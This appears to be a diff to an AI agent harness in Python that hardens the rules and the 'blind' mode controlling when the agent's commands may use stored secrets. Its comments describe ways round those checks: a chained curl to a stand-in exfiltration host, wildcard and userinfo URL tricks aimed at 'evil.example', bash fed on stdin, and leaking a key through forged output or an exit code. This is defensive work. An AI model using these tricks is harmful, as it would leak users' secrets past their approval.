@@ -97,7 +97,9 @@ def _trim_output(text: str) -> str:
 
 def _session_result(session, output: str, ended: bool, timed_out: bool) -> str:
     """Turn one read from a live command into the text the model sees."""
-    output = _trim_output(output)
+    # A blind call's output stops here: `_blind_result` then reads the harness's
+    # own words only, never something the command printed to look like them.
+    output = "" if _background.PINNED.get() else _trim_output(output)
 
     if timed_out:
         session.close()
@@ -4033,25 +4035,47 @@ _BLIND = "blind"
 _SECRET_MODES = ("ask", "blind", "deny")
 
 
+def _has_stdin(arguments: dict) -> bool:
+    return bool(str(arguments.get("stdin") or "").strip())
+
+
+def _rule_names_host(pattern: str, url: str) -> bool:
+    """Whether a `call_api` rule's own host is the one `url` goes to.
+
+    Matched as text alone, a `*` in the host runs on past the `/`:
+    `https://*.x.com/*` covered `https://evil.example/.x.com/`.
+    """
+    from urllib.parse import urlsplit
+    named = re.match(r"[^/]+://([^/]+)", pattern)
+    sent_to = permissions.destinations("call_api", {"url": url})
+    if not named or sent_to is None:
+        return False
+    netloc = urlsplit(url).netloc.rpartition("@")[2].lower()    # `api.x.com:1@evil.example`
+    return (urlsplit(url).hostname or "").rstrip(".") == sent_to[0] \
+        and fnmatch.fnmatchcase(netloc, named.group(1).lower())
+
+
 def _secret_rule_covers(function_name: str, arguments: dict) -> bool:
     """Whether a `SECRET_RULES` rule allows this call - the whole of it."""
     target = permissions.target_for(arguments)
     if not target:
         return False
     shell = function_name in ("run_cmd", "send_input", "run_python")
+    if shell and _has_stdin(arguments):
+        return False        # a rule names the command, not what it is fed (`bash`)
     for rule in config.SECRET_RULES or []:
         if not isinstance(rule, str) or not permissions.matches(
                 rule, function_name, target, granting=True):
             continue
         _, pattern = permissions._split_rule(rule)
-        if shell and re.search(r"[*?[]", re.sub(r"\[[*?[]\]", "", pattern)):
-            # A wildcard in a command is room for an option or a second host
-            # (`-x proxy`, `evil.example`): for a command, only the exact one.
-            continue
-        # As for allow rules: `run_cmd(curl https://api.x.com/*)` is not a
-        # rule for `curl https://api.x.com/a; curl evil.example?k=...`.
-        if shell and (permissions.chains_a_second_command(pattern, target)
-                      or permissions.git_runs_another_program(pattern, target)):
+        if shell:
+            # Only the exact command. A wildcard is room for an option or a
+            # second host (`-x proxy`, `evil.example`), and so is the
+            # "<pattern> <anything>" a permission rule covers.
+            if re.search(r"[*?[]", re.sub(r"\[[*?[]\]", "", pattern)) \
+                    or re.sub(r"\[([*?[])\]", r"\1", pattern) != target:
+                continue
+        elif function_name == "call_api" and pattern and not _rule_names_host(pattern, target):
             continue
         return True
     return False
@@ -4059,9 +4083,27 @@ def _secret_rule_covers(function_name: str, arguments: dict) -> bool:
 
 def _exact_secret_rule(function_name: str, arguments: dict) -> str:
     """A `SECRET_RULES` rule for exactly this call, its wildcards escaped."""
+    if _has_stdin(arguments):
+        return ""
     target = permissions.target_for(arguments)
     escaped = re.sub(r"([*?[])", r"[\1]", target)     # not inside the f-string: 3.10
     return f"{function_name}({escaped})" if target else ""
+
+
+def secret_call_shown(arguments: dict) -> str:
+    """The whole call, redacted, for the question about it.
+
+    A yes there is the only question asked, so everything that will run is in
+    it: the script fed to `bash` on stdin, all of a snippet, a request's body.
+    """
+    target = permissions.target_for(arguments)
+    parts = [target] if target else []
+    for key, value in arguments.items():
+        if value in (None, "") or (isinstance(value, str) and value.strip() == target):
+            continue
+        parts.append(f"{key}: " + (value if isinstance(value, str)
+                                   else json.dumps(value, ensure_ascii=False, default=str)))
+    return vault.redact("\n".join(parts))
 
 
 def _ask_secret(title: str, shown: str, names: list, question: str,
@@ -4127,8 +4169,7 @@ def _secret_use(function_name: str, arguments: dict):
     if isinstance(sys.stdout, config.HeadlessOutput):
         return _secret_refused(function_name, arguments, names,
                                "this is a -p run, with nobody to ask")
-    shown = vault.redact(permissions.target_for(arguments)
-                         or json.dumps(arguments, ensure_ascii=False)[:400])
+    shown = secret_call_shown(arguments)
     where = ", ".join(hosts) if hosts else ""
     rule = "" if hosts else _exact_secret_rule(function_name, arguments)
     choices = [("y", "Run it")]
@@ -4174,14 +4215,21 @@ def _secret_use(function_name: str, arguments: dict):
 
 
 def _blind_result(function_name: str, result) -> str:
-    """What the model is told of a call run under `SECRET_USE=blind`: how it ended."""
+    """What the model is told of a call run under `SECRET_USE=blind`: how it ended.
+
+    Read only where the harness itself wrote it, for the tool that writes it
+    there. Looked for anywhere in the text, a command answered with its
+    secret: `[System] <the key reversed>`, `(exit code <the key as a number>)`.
+    """
     text = result if isinstance(result, str) else str(result)
     if text.startswith(config.TOOL_REFUSAL_PREFIX):
         return text.split("\n", 1)[0]           # the harness's own words, no output
-    code = re.search(r"\(exit code (-?\d+)\)", text[:300])
-    status = re.search(r"Status: (\d{3})", text)
-    if "[Waiting]" in text:
-        outcome = "it is still running, waiting for input"
+    command = function_name in ("run_cmd", "send_input")
+    code = command and re.match(r"\[Error\] Command failed \(exit code (-?\d+)\)\.", text)
+    status = function_name == "call_api" and re.match(
+        r"\[API Response\]\n\u2022 Status: (\d{3}) ", text)
+    if command and text.startswith("[Waiting]"):
+        outcome = "it was stopped, waiting for input"
     elif code:
         outcome = f"exit code {code.group(1)}"
     elif status:
@@ -4469,6 +4517,8 @@ def _dispatch(function_name: str, arguments: dict) -> str | None:
             result = (f"[Error] '{function_name}' raised {type(error).__name__}: {error}. "
                       "Nothing was completed. Check the arguments against the tool's "
                       "parameters and call it again.")
+            if held == _BLIND:
+                result = _blind_result(function_name, result)
         finally:
             config.POLICY_AUTO_ALLOW = False
         try:
